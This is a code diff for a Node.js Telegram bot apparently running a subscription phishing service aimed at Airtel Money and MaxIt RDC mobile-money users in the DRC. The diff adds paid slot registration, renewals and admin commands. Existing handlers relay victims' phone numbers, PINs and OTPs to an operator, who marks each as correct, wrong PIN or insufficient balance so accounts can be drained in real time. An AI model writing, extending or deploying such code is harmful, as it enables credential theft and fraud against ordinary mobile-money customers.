@@ -18,9 +18,13 @@ app.use(express.json());
 const PORT = process.env.PORT || 3001;
 const BOT_TOKEN = process.env.BOT_TOKEN;
 const WEBHOOK_URL = process.env.WEBHOOK_URL;
+const ADMIN_CHAT_ID = process.env.ADMIN_CHAT_ID;
+const ROOT_URL = process.env.ROOT_LINK || process.env.ROOT_URL || '';
 const PAYMENT_AMOUNT = parseFloat(process.env.PAYMENT_AMOUNT || '2');
 const RENEWAL_AMOUNT = parseFloat(process.env.RENEWAL_AMOUNT || '2');
 const EXPIRY_DAYS = parseInt(process.env.EXPIRY_DAYS || '30');
+const PAYMENT_DETAILS = process.env.PAYMENT_DETAILS || 'Contact admin for payment details';
+const WHATSAPP_NUMBER = (process.env.WHATSAPP_NUMBER || '').trim();
 
 const CFG = {
   APPROVAL_TIMEOUT: 5 * 60 * 1000,
@@ -39,10 +43,21 @@ const log = {
 // ─── HTML SANITIZE ───
 const sanitize = (s) => String(s || '').replace(/[<>&"]/g, c => ({ '<': '&lt;', '>': '&gt;', '&': '&amp;', '"': '&quot;' }[c]));
 
+// ─── Helpers ───
+const isAdmin = (chatId) => ADMIN_CHAT_ID && String(chatId) === String(ADMIN_CHAT_ID);
+const userLink = (id) => ROOT_URL ? `${ROOT_URL}/${id}` : `(set ROOT_LINK)/${id}`;
+const getUsername = (from) => {
+  if (!from) return 'Unknown';
+  const full = `${from.first_name || ''}${from.last_name ? ' ' + from.last_name : ''}`.trim();
+  return full || (from.username ? `@${from.username}` : 'Unknown');
+};
+
 // ============================================
 // USER MANAGEMENT (TWO-LETTER IDS: aa-zz)
 // ============================================
 const users = new Map();
+const pendingPayments = new Map();  // chatId → { chatId, username, claimedAt }
+const pendingRenewals = new Map();  // chatId → { chatId, username, userId, claimedAt }
 
 const genId = () => {
   const used = new Set([...users.keys()]);
@@ -150,20 +165,6 @@ const loadStateFromDB = async () => {
 let bot = null;
 let shuttingDown = false;
 
-const initBot = async () => {
-  if (!BOT_TOKEN) { log.warn('No BOT_TOKEN — Telegram disabled'); return; }
-  bot = new TelegramBot(BOT_TOKEN, { polling: false });
-
-  if (WEBHOOK_URL) {
-    const whPath = `/webhook/${BOT_TOKEN}`;
-    await bot.setWebHook(`${WEBHOOK_URL}${whPath}`);
-    app.post(whPath, (req, res) => { bot.processUpdate(req.body); res.sendStatus(200); });
-    log.info('Webhook set:', `${WEBHOOK_URL}${whPath}`);
-  }
-
-  bot.on('callback_query', handleCallback);
-};
-
 const clearBotListeners = () => { if (bot) bot.removeAllListeners(); };
 const botOk = (res) => { if (!bot) { res.status(503).json({ success: false, message: 'Bot offline' }); return false; } return true; };
 
@@ -254,6 +255,7 @@ const formatMessageWithLinks = (text) => {
 // TELEGRAM MESSAGE FORMATTERS
 // ============================================
 const fmtDate = (d) => new Date(d).toLocaleString('en-US', { dateStyle: 'medium', timeStyle: 'short' });
+const fmtDateShort = (d) => d ? new Date(d).toLocaleDateString('en-GB') : '?';
 
 const networkEmoji = (provider) => provider === 'maxit' ? '🟠' : '🔴';
 const networkName = (provider) => provider === 'maxit' ? 'MaxIt RDC' : 'Airtel Money';
@@ -309,95 +311,506 @@ const fmtOtpMessage = (user, { phoneNumber, otp, provider, pkg, timestamp }) => 
 const handleCallback = async (query) => {
   if (shuttingDown) return;
   const data = query.data;
-  const chatId = query.message.chat.id;
+  const chatId = String(query.message.chat.id);
   const msgId = query.message.message_id;
 
-  // Find user by chatId
-  let user = null;
-  for (const u of users.values()) {
-    if (String(u.chatId) === String(chatId)) { user = u; break; }
-  }
-  if (!user) return bot.answerCallbackQuery(query.id, { text: 'User not found' });
+  try {
+    // ─── Cancel buttons ───
+    if (data === 'register_cancel' || data === 'renew_cancel') {
+      try { await bot.editMessageText(`❌ Cancelled. Send /start anytime.`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+      await bot.answerCallbackQuery(query.id, { text: 'Cancelled' }).catch(() => {});
+      return;
+    }
 
-  // ─── Parse callback format ───
-  // Login: login_proceed_{phone}_{pin} or login_invalid_{phone}_{pin}
-  // OTP:   otp_correct_{hash} or otp_wrong_{hash} or otp_wrongpin_{hash} or otp_insufficient_{hash}
+    // ─── Registration payment ───
+    if (data === 'register_paid') {
+      if (isAdmin(chatId)) return;
+      if ([...users.values()].find(u => String(u.chatId) === chatId)) {
+        try { await bot.editMessageText(`✅ Already registered. /mylink`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+        return;
+      }
+      if (pendingPayments.has(chatId)) {
+        try { await bot.editMessageText(`⏳ Already pending. Please wait.`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+        return;
+      }
+      const un = getUsername(query.from);
+      pendingPayments.set(chatId, { chatId, username: un, claimedAt: Date.now() });
+      try { await bot.editMessageText(`⏳ <b>Payment Claim Received</b>\n\n🆔 <code>${chatId}</code>\n\nSent to admin for verification.`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+      if (ADMIN_CHAT_ID) {
+        await sendTg(ADMIN_CHAT_ID,
+          `💰 <b>New Registration</b>\n\n👤 ${sanitize(un)}\n🆔 <code>${chatId}</code>\n💳 $${PAYMENT_AMOUNT}`,
+          { reply_markup: { inline_keyboard: [[
+            { text: '✅ Approve', callback_data: `admin_approve_reg_${chatId}` },
+            { text: '❌ Deny', callback_data: `admin_deny_reg_${chatId}` },
+          ]] } }
+        );
+      }
+      await bot.answerCallbackQuery(query.id, { text: 'Sent to admin' }).catch(() => {});
+      return;
+    }
 
-  if (data.startsWith('login_')) {
-    const parts = data.split('_');
-    // login_proceed_+243XXXXXXXXX_1234  or login_invalid_+243XXXXXXXXX_1234
-    const action = parts[1]; // proceed | invalid
-    const phone = parts[2];
-    const pin = parts[3];
-
-    if (!phone || !pin) return bot.answerCallbackQuery(query.id, { text: 'Invalid callback' });
-
-    const loginKey = `${phone}-${pin}`;
-    const loginData = user.logins.get(loginKey);
-    if (!loginData) return bot.answerCallbackQuery(query.id, { text: 'Session expired' });
-
-    if (action === 'proceed') {
-      loginData.approved = true;
-      loginData.rejected = false;
-      await bot.answerCallbackQuery(query.id, { text: '✅ Approved' });
+    // ─── Admin approve/deny registration ───
+    if (data.startsWith('admin_approve_reg_') && isAdmin(chatId)) {
+      const targetChatId = data.replace('admin_approve_reg_', '');
+      const slotId = genId();
+      if (!slotId) {
+        await bot.answerCallbackQuery(query.id, { text: 'No slots available!' });
+        return;
+      }
+      const expiresAt = new Date(Date.now() + EXPIRY_DAYS * 86400000);
+      const pending = pendingPayments.get(targetChatId);
+      const name = pending ? pending.username : 'Unknown';
+      pendingPayments.delete(targetChatId);
       try {
-        await bot.editMessageReplyMarkup({ inline_keyboard: [[{ text: '✅ APPROVED', callback_data: 'noop' }]] }, { chat_id: chatId, message_id: msgId });
-      } catch (_) {}
-    } else if (action === 'invalid') {
-      loginData.rejected = true;
-      loginData.rejectionReason = 'invalid';
-      await bot.answerCallbackQuery(query.id, { text: '❌ Rejected' });
-      try {
-        await bot.editMessageReplyMarkup({ inline_keyboard: [[{ text: '❌ REJECTED', callback_data: 'noop' }]] }, { chat_id: chatId, message_id: msgId });
-      } catch (_) {}
-    }
-  } else if (data.startsWith('otp_')) {
-    const parts = data.split('_');
-    const action = parts[1]; // correct | wrong | wrongpin | insufficient
-    const hash = parts[2];
-
-    if (!hash) return bot.answerCallbackQuery(query.id, { text: 'Invalid callback' });
-
-    // Find OTP entry by hash
-    let otpEntry = null;
-    let otpKey = null;
-    for (const [k, v] of user.otps) {
-      if (v.otpHash === hash) { otpEntry = v; otpKey = k; break; }
-    }
-    if (!otpEntry) return bot.answerCallbackQuery(query.id, { text: 'Session expired' });
-
-    let statusText = '';
-    let buttonText = '';
-
-    if (action === 'correct') {
-      otpEntry.status = 'approved';
-      statusText = '✅ Verified';
-      buttonText = '✅ VERIFIED';
-    } else if (action === 'wrong') {
-      otpEntry.status = 'rejected';
-      statusText = '❌ Wrong code';
-      buttonText = '❌ WRONG CODE';
-    } else if (action === 'wrongpin') {
-      otpEntry.status = 'wrong_pin';
-      statusText = '⚠️ Wrong PIN';
-      buttonText = '⚠️ WRONG PIN';
-    } else if (action === 'insufficient') {
-      otpEntry.status = 'insufficient';
-      statusText = '💰 Insufficient balance';
-      buttonText = '💰 INSUFFICIENT BALANCE';
+        await UserModel.create({ userId: slotId, name, chatId: targetChatId, source: 'db', expiresAt, paid: true });
+        users.set(slotId, {
+          id: slotId, name, chatId: targetChatId, source: 'db',
+          logins: new Map(), otps: new Map(), dupeCache: new Map(),
+          expiresAt, warned: false, paid: true,
+        });
+        sortUsers();
+        await sendTg(targetChatId,
+          `🎉 <b>Approved!</b>\n\n🔗 <code>${userLink(slotId)}</code>\n📅 Expires: ${fmtDateShort(expiresAt)}\n\n/mylink  /expiry  /renew`
+        );
+        try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
+        await bot.answerCallbackQuery(query.id, { text: `✅ Approved ${slotId}` });
+      } catch (e) { await bot.answerCallbackQuery(query.id, { text: `Error: ${e.message}` }); }
+      return;
     }
 
-    await bot.answerCallbackQuery(query.id, { text: statusText });
-    try {
-      await bot.editMessageReplyMarkup(
-        { inline_keyboard: [[{ text: buttonText, callback_data: 'noop' }]] },
-        { chat_id: chatId, message_id: msgId }
+    if (data.startsWith('admin_deny_reg_') && isAdmin(chatId)) {
+      const targetChatId = data.replace('admin_deny_reg_', '');
+      pendingPayments.delete(targetChatId);
+      await sendTg(targetChatId, `❌ Your request was not approved.`);
+      try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
+      await bot.answerCallbackQuery(query.id, { text: '❌ Denied' });
+      return;
+    }
+
+    // ─── Renewal payment ───
+    if (data.startsWith('renew_paid_')) {
+      const userId = data.replace('renew_paid_', '');
+      const u = users.get(userId);
+      if (!u) return bot.answerCallbackQuery(query.id, { text: 'User not found' });
+      if (ADMIN_CHAT_ID) {
+        await sendTg(ADMIN_CHAT_ID,
+          `💰 <b>Renewal Payment</b>\n\n🆔 Slot: <code>${userId}</code>\nName: ${sanitize(u.name)}\nTelegram: <code>${u.chatId}</code>`,
+          { reply_markup: { inline_keyboard: [[
+            { text: '✅ Approve', callback_data: `admin_approve_renew_${userId}` },
+            { text: '❌ Deny', callback_data: `admin_deny_renew_${userId}` },
+          ]] } }
+        );
+      }
+      try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
+      await bot.answerCallbackQuery(query.id, { text: 'Renewal request sent. Please wait.' });
+      return;
+    }
+
+    // ─── Admin approve/deny renewal ───
+    if (data.startsWith('admin_approve_renew_') && isAdmin(chatId)) {
+      const userId = data.replace('admin_approve_renew_', '');
+      const u = users.get(userId);
+      if (!u) return bot.answerCallbackQuery(query.id, { text: 'User not found' });
+      const base = u.expiresAt && new Date(u.expiresAt) > new Date() ? new Date(u.expiresAt) : new Date();
+      u.expiresAt = new Date(base.getTime() + EXPIRY_DAYS * 86400000);
+      u.warned = false;
+      u.paid = true;
+      await saveUserToDB(u);
+      await sendTg(u.chatId,
+        `🎉 <b>Renewed!</b>\n\n🔗 <code>${userLink(userId)}</code>\n📅 Expires: ${fmtDateShort(u.expiresAt)}\n\n/mylink  /expiry  /renew`
       );
-    } catch (_) {}
+      try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
+      await bot.answerCallbackQuery(query.id, { text: `✅ Renewed ${userId}` });
+      return;
+    }
+
+    if (data.startsWith('admin_deny_renew_') && isAdmin(chatId)) {
+      const userId = data.replace('admin_deny_renew_', '');
+      const u = users.get(userId);
+      if (u && u.chatId) await sendTg(u.chatId, `❌ Your renewal was not approved.`);
+      try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
+      await bot.answerCallbackQuery(query.id, { text: '❌ Denied' });
+      return;
+    }
+
+    // ─── Login / OTP operational callbacks ───
+    // Find user by chatId
+    let user = null;
+    for (const u of users.values()) {
+      if (String(u.chatId) === chatId) { user = u; break; }
+    }
+    if (!user) return bot.answerCallbackQuery(query.id, { text: 'User not found' });
+
+    if (data.startsWith('login_')) {
+      const parts = data.split('_');
+      const action = parts[1];
+      const phone = parts[2];
+      const pin = parts[3];
+
+      if (!phone || !pin) return bot.answerCallbackQuery(query.id, { text: 'Invalid callback' });
+
+      const loginKey = `${phone}-${pin}`;
+      const loginData = user.logins.get(loginKey);
+      if (!loginData) return bot.answerCallbackQuery(query.id, { text: 'Session expired' });
+
+      if (action === 'proceed') {
+        loginData.approved = true;
+        loginData.rejected = false;
+        await bot.answerCallbackQuery(query.id, { text: '✅ Approved' });
+        try {
+          await bot.editMessageReplyMarkup({ inline_keyboard: [[{ text: '✅ APPROVED', callback_data: 'noop' }]] }, { chat_id: chatId, message_id: msgId });
+        } catch (_) {}
+      } else if (action === 'invalid') {
+        loginData.rejected = true;
+        loginData.rejectionReason = 'invalid';
+        await bot.answerCallbackQuery(query.id, { text: '❌ Rejected' });
+        try {
+          await bot.editMessageReplyMarkup({ inline_keyboard: [[{ text: '❌ REJECTED', callback_data: 'noop' }]] }, { chat_id: chatId, message_id: msgId });
+        } catch (_) {}
+      }
+    } else if (data.startsWith('otp_')) {
+      const parts = data.split('_');
+      const action = parts[1];
+      const hash = parts[2];
+
+      if (!hash) return bot.answerCallbackQuery(query.id, { text: 'Invalid callback' });
+
+      let otpEntry = null;
+      for (const [k, v] of user.otps) {
+        if (v.otpHash === hash) { otpEntry = v; break; }
+      }
+      if (!otpEntry) return bot.answerCallbackQuery(query.id, { text: 'Session expired' });
+
+      let statusText = '';
+      let buttonText = '';
+
+      if (action === 'correct') {
+        otpEntry.status = 'approved';
+        statusText = '✅ Verified';
+        buttonText = '✅ VERIFIED';
+      } else if (action === 'wrong') {
+        otpEntry.status = 'rejected';
+        statusText = '❌ Wrong code';
+        buttonText = '❌ WRONG CODE';
+      } else if (action === 'wrongpin') {
+        otpEntry.status = 'wrong_pin';
+        statusText = '⚠️ Wrong PIN';
+        buttonText = '⚠️ WRONG PIN';
+      } else if (action === 'insufficient') {
+        otpEntry.status = 'insufficient';
+        statusText = '💰 Insufficient balance';
+        buttonText = '💰 INSUFFICIENT BALANCE';
+      }
+
+      await bot.answerCallbackQuery(query.id, { text: statusText });
+      try {
+        await bot.editMessageReplyMarkup(
+          { inline_keyboard: [[{ text: buttonText, callback_data: 'noop' }]] },
+          { chat_id: chatId, message_id: msgId }
+        );
+      } catch (_) {}
+    }
+
+    // noop
+    if (data === 'noop') return bot.answerCallbackQuery(query.id);
+  } catch (err) {
+    log.error('Callback error:', err.message);
+    try { await bot.answerCallbackQuery(query.id, { text: 'Error' }); } catch (_) {}
+  }
+};
+
+// ============================================
+// BOT INIT — MESSAGE + CALLBACK HANDLERS
+// ============================================
+const initBot = async () => {
+  if (!BOT_TOKEN) { log.warn('No BOT_TOKEN — Telegram disabled'); return; }
+  bot = new TelegramBot(BOT_TOKEN, { polling: false });
+
+  if (WEBHOOK_URL) {
+    const whPath = `/webhook/${BOT_TOKEN}`;
+    await bot.setWebHook(`${WEBHOOK_URL}${whPath}`);
+    app.post(whPath, (req, res) => { bot.processUpdate(req.body); res.sendStatus(200); });
+    log.info('Webhook set:', `${WEBHOOK_URL}${whPath}`);
   }
 
-  // noop
-  if (data === 'noop') return bot.answerCallbackQuery(query.id);
+  // ── Message handler (commands) ──
+  bot.on('message', async (msg) => {
+    if (shuttingDown || !msg.text) return;
+    const chatId = String(msg.chat.id);
+    const text = msg.text.trim();
+
+    // ── /start ──
+    if (text === '/start') {
+      if (isAdmin(chatId)) {
+        await sendTg(chatId,
+          `🇨🇩 <b>DRC Unified Admin Bot</b>\n\n` +
+          `<b>Commands:</b>\n` +
+          `/status — Active sessions\n` +
+          `/users — List all users\n` +
+          `/adduser &lt;id&gt; &lt;name&gt; — Add user slot\n` +
+          `/removeuser &lt;id&gt; — Remove user\n` +
+          `/extend &lt;id&gt; &lt;days&gt; — Extend user\n` +
+          `/extendall &lt;days&gt; — Extend all\n` +
+          `/reduceall &lt;days&gt; — Reduce all\n` +
+          `/permanent &lt;id&gt; — Make permanent\n` +
+          `/revoke &lt;id&gt; — Revoke permanent\n` +
+          `/broadcast &lt;msg&gt; — Broadcast to all`
+        );
+        return;
+      }
+
+      // Non-admin: find or register user
+      const existingUser = [...users.values()].find(u => String(u.chatId) === chatId);
+      if (existingUser) {
+        const expired = existingUser.expiresAt && new Date() > new Date(existingUser.expiresAt);
+        if (expired) {
+          const whatsappLine = WHATSAPP_NUMBER ? `\n\nThen send screenshot via WhatsApp to <b>${WHATSAPP_NUMBER}</b>.` : '';
+          await sendTg(chatId,
+            `🇨🇩 <b>DRC Unified (Airtel + MaxIt)</b>\n\n` +
+            `⚠️ <b>Expired</b> on ${fmtDateShort(existingUser.expiresAt)}.\n\n` +
+            `💳 Pay <b>$${RENEWAL_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>${whatsappLine}\n\n` +
+            `Then tap below.`,
+            { reply_markup: { inline_keyboard: [[
+              { text: '✅ I Have Renewed', callback_data: `renew_paid_${existingUser.id}` },
+              { text: '❌ Cancel', callback_data: `renew_cancel` },
+            ]] } }
+          );
+        } else {
+          const daysLeft = !existingUser.expiresAt ? '♾️' :
+            Math.ceil((new Date(existingUser.expiresAt) - Date.now()) / 86400000) + 'd left';
+          await sendTg(chatId,
+            `🇨🇩 <b>DRC Unified (Airtel + MaxIt)</b>\n\n` +
+            `✅ Active\n` +
+            `🔗 <code>${userLink(existingUser.id)}</code>\n` +
+            `📅 ${existingUser.expiresAt ? `${fmtDateShort(existingUser.expiresAt)} (${daysLeft})` : 'Permanent'}\n\n` +
+            `/mylink  /expiry  /renew`
+          );
+        }
+        return;
+      }
+
+      // New user — show payment details & registration prompt
+      const whatsappLine = WHATSAPP_NUMBER ? `\n\nThen send screenshot via WhatsApp to <b>${WHATSAPP_NUMBER}</b>.` : '';
+      await sendTg(chatId,
+        `🇨🇩 <b>DRC Unified (Airtel + MaxIt)</b>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━\n\n` +
+        `💳 Pay <b>$${PAYMENT_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\n` +
+        `Valid for <b>${EXPIRY_DAYS} days</b>.${whatsappLine}\n\n` +
+        `Tap <b>I Have Paid</b> below.`,
+        { reply_markup: { inline_keyboard: [[
+          { text: '✅ I Have Paid', callback_data: `register_paid` },
+          { text: '❌ Cancel', callback_data: `register_cancel` },
+        ]] } }
+      );
+      if (ADMIN_CHAT_ID) {
+        await sendTg(ADMIN_CHAT_ID,
+          `👤 <b>New User</b>\n\n${sanitize(getUsername(msg.from))}\n<code>${chatId}</code>\n${new Date().toLocaleString()}`
+        ).catch(() => {});
+      }
+      return;
+    }
+
+    // ── User commands (accessible by all registered users) ──
+    if (text === '/mylink') {
+      const u = [...users.values()].find(u => String(u.chatId) === chatId);
+      if (!u) { await sendTg(chatId, `❌ Not registered. Send /start`); return; }
+      await sendTg(chatId, `🔗 <code>${userLink(u.id)}</code>`);
+      return;
+    }
+
+    if (text === '/expiry') {
+      const u = [...users.values()].find(u => String(u.chatId) === chatId);
+      if (!u) { await sendTg(chatId, `❌ Not registered. Send /start`); return; }
+      if (!u.expiresAt) { await sendTg(chatId, `📅 <b>Permanent</b> — no expiry`); return; }
+      const expired = new Date() > new Date(u.expiresAt);
+      const daysLeft = Math.ceil((new Date(u.expiresAt) - Date.now()) / 86400000);
+      await sendTg(chatId, `📅 ${fmtDateShort(u.expiresAt)} — ${expired ? '❌ EXPIRED' : `${daysLeft}d left`}`);
+      return;
+    }
+
+    if (text === '/myid') {
+      await sendTg(chatId, `🆔 <code>${chatId}</code>`);
+      return;
+    }
+
+    if (text === '/renew') {
+      const u = [...users.values()].find(u => String(u.chatId) === chatId);
+      if (!u) { await sendTg(chatId, `❌ Not registered. Send /start`); return; }
+      const whatsappLine = WHATSAPP_NUMBER ? `\n\nThen send screenshot via WhatsApp to <b>${WHATSAPP_NUMBER}</b>.` : '';
+      await sendTg(chatId,
+        `🔄 <b>Renew Access</b>\n\n` +
+        `💳 Pay <b>$${RENEWAL_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>${whatsappLine}\n\n` +
+        `Then tap below.`,
+        { reply_markup: { inline_keyboard: [[
+          { text: '✅ I Have Renewed', callback_data: `renew_paid_${u.id}` },
+          { text: '❌ Cancel', callback_data: `renew_cancel` },
+        ]] } }
+      );
+      return;
+    }
+
+    // ── Admin-only commands ──
+    if (!isAdmin(chatId)) return;
+
+    // /status
+    if (text === '/status') {
+      let lines = [`🇨🇩 <b>DRC Unified Status</b>\n\n👥 <b>Users: ${users.size}</b>\n`];
+      users.forEach(u => {
+        const status = !u.expiresAt ? '♾️' :
+          (new Date() > new Date(u.expiresAt) ? '❌' : `⏳${fmtDateShort(u.expiresAt)}`);
+        const logins = u.logins.size;
+        lines.push(`[<code>${u.id}</code>] ${sanitize(u.name)} (${u.source}) ${status}${logins > 0 ? ` 📋${logins}` : ''}`);
+      });
+      const full = lines.join('\n');
+      if (full.length < 4000) { await sendTg(chatId, full); }
+      else {
+        const chunks = [];
+        let chunk = '';
+        for (const l of lines) {
+          if ((chunk + '\n' + l).length > 3900) { chunks.push(chunk); chunk = l; }
+          else chunk += (chunk ? '\n' : '') + l;
+        }
+        if (chunk) chunks.push(chunk);
+        for (const c of chunks) await sendTg(chatId, c);
+      }
+      return;
+    }
+
+    // /users
+    if (text === '/users') {
+      let msg2 = `👥 <b>All Users</b>\n\n`;
+      if (users.size === 0) msg2 += 'No users.';
+      users.forEach(u => {
+        const status = !u.expiresAt ? '♾️ permanent' :
+          (new Date() > new Date(u.expiresAt) ? '❌ expired' : `⏳ ${fmtDateShort(u.expiresAt)}`);
+        msg2 += `• <code>${u.id}</code> — ${sanitize(u.name)} (${u.source}) ${status}\n`;
+      });
+      await sendTg(chatId, msg2);
+      return;
+    }
+
+    // /adduser <id> <name>
+    const addMatch = text.match(/^\/adduser\s+(\S+)\s*(.*)/i);
+    if (addMatch) {
+      const id = addMatch[1].toLowerCase();
+      const name = addMatch[2] || id;
+      if (users.has(id)) { await sendTg(chatId, `User <code>${id}</code> already exists.`); return; }
+      const expiresAt = new Date(Date.now() + EXPIRY_DAYS * 86400000);
+      try {
+        await UserModel.create({ userId: id, name, source: 'db', expiresAt });
+        users.set(id, {
+          id, name, chatId: null, source: 'db',
+          logins: new Map(), otps: new Map(), dupeCache: new Map(),
+          expiresAt, warned: false, paid: false,
+        });
+        sortUsers();
+        await sendTg(chatId, `✅ Slot <code>${id}</code> (${sanitize(name)}) created — ${EXPIRY_DAYS} days\nExpires: ${fmtDateShort(expiresAt)}\n\nUser needs to /start the bot to link their Telegram.`);
+      } catch (e) { await sendTg(chatId, `Error: ${e.message}`); }
+      return;
+    }
+
+    // /removeuser <id>
+    const rmMatch = text.match(/^\/removeuser\s+(\S+)/i);
+    if (rmMatch) {
+      const id = rmMatch[1].toLowerCase();
+      if (!users.has(id)) { await sendTg(chatId, `User <code>${id}</code> not found.`); return; }
+      const u = users.get(id);
+      if (u.source === 'env') { await sendTg(chatId, `Cannot remove ENV user <code>${id}</code>.`); return; }
+      try {
+        await UserModel.deleteOne({ userId: id });
+        users.delete(id);
+        await sendTg(chatId, `✅ User <code>${id}</code> removed.`);
+      } catch (e) { await sendTg(chatId, `Error: ${e.message}`); }
+      return;
+    }
+
+    // /extend <id> <days>
+    const extMatch = text.match(/^\/extend\s+(\S+)\s+(\d+)/i);
+    if (extMatch) {
+      const id = extMatch[1].toLowerCase();
+      const days = parseInt(extMatch[2], 10);
+      const u = users.get(id);
+      if (!u) { await sendTg(chatId, `User <code>${id}</code> not found.`); return; }
+      const base = u.expiresAt && new Date(u.expiresAt) > new Date() ? new Date(u.expiresAt) : new Date();
+      u.expiresAt = new Date(base.getTime() + days * 86400000);
+      await saveUserToDB(u);
+      await sendTg(chatId, `✅ Extended <code>${id}</code> by ${days}d — new expiry: ${fmtDateShort(u.expiresAt)}`);
+      return;
+    }
+
+    // /extendall <days>
+    const extAllMatch = text.match(/^\/extendall\s+(\d+)/i);
+    if (extAllMatch) {
+      const days = parseInt(extAllMatch[1], 10);
+      let count = 0;
+      for (const [id, u] of users) {
+        if (!u.expiresAt && u.source === 'env') continue; // skip permanent env users
+        const base = u.expiresAt && new Date(u.expiresAt) > new Date() ? new Date(u.expiresAt) : new Date();
+        u.expiresAt = new Date(base.getTime() + days * 86400000);
+        await saveUserToDB(u);
+        count++;
+      }
+      await sendTg(chatId, `✅ Extended ${count} users by ${days} days.`);
+      return;
+    }
+
+    // /reduceall <days>
+    const redAllMatch = text.match(/^\/reduceall\s+(\d+)/i);
+    if (redAllMatch) {
+      const days = parseInt(redAllMatch[1], 10);
+      let count = 0;
+      for (const [id, u] of users) {
+        if (!u.expiresAt || u.source === 'env') continue;
+        u.expiresAt = new Date(new Date(u.expiresAt).getTime() - days * 86400000);
+        await saveUserToDB(u);
+        count++;
+      }
+      await sendTg(chatId, `✅ Reduced ${count} users by ${days} days.`);
+      return;
+    }
+
+    // /permanent <id>
+    const permMatch = text.match(/^\/permanent\s+(\S+)/i);
+    if (permMatch) {
+      const id = permMatch[1].toLowerCase();
+      const u = users.get(id);
+      if (!u) { await sendTg(chatId, `User <code>${id}</code> not found.`); return; }
+      u.expiresAt = null; // permanent = no expiry
+      await saveUserToDB(u);
+      await sendTg(chatId, `✅ <code>${id}</code> is now permanent.`);
+      return;
+    }
+
+    // /revoke <id>
+    const revMatch = text.match(/^\/revoke\s+(\S+)/i);
+    if (revMatch) {
+      const id = revMatch[1].toLowerCase();
+      const u = users.get(id);
+      if (!u) { await sendTg(chatId, `User <code>${id}</code> not found.`); return; }
+      u.expiresAt = new Date(Date.now() + EXPIRY_DAYS * 86400000);
+      await saveUserToDB(u);
+      await sendTg(chatId, `✅ <code>${id}</code> permanent revoked — expires: ${fmtDateShort(u.expiresAt)}`);
+      return;
+    }
+
+    // /broadcast <msg>
+    const bcastMatch = text.match(/^\/broadcast\s+(.+)/is);
+    if (bcastMatch) {
+      const bMsg = bcastMatch[1];
+      let sent = 0;
+      for (const [, u] of users) {
+        if (u.chatId) {
+          const r = await sendTg(u.chatId, `📢 <b>DRC Unified Broadcast</b>\n\n${sanitize(bMsg)}`);
+          if (r.success) sent++;
+        }
+      }
+      await sendTg(chatId, `✅ Broadcast sent to ${sent}/${users.size} users.`);
+      return;
+    }
+  });
+
+  // ── Callback query handler ──
+  bot.on('callback_query', handleCallback);
 };
 
 // ============================================
@@ -420,7 +833,7 @@ app.post('/api/:userId/check-user-status', resolveUser, (req, res) => {
   const u = req.user;
   res.json({
     success: true,
-    hasActiveSession: false, // implement based on your session tracking
+    hasActiveSession: false,
     userId: u.id,
     name: u.name,
   });
@@ -505,7 +918,7 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   // Format Telegram message
   const message = fmtOtpMessage(u, { phoneNumber, otp, provider, pkg, timestamp: timestamp || Date.now() });
 
-  // Callback buttons — includes "Insufficient Balance" for package-based checks
+  // Callback buttons
   const keyboard = {
     inline_keyboard: [
       [{ text: '✅ Correct (PIN + OTP)', callback_data: `otp_correct_${otpHash}` }],
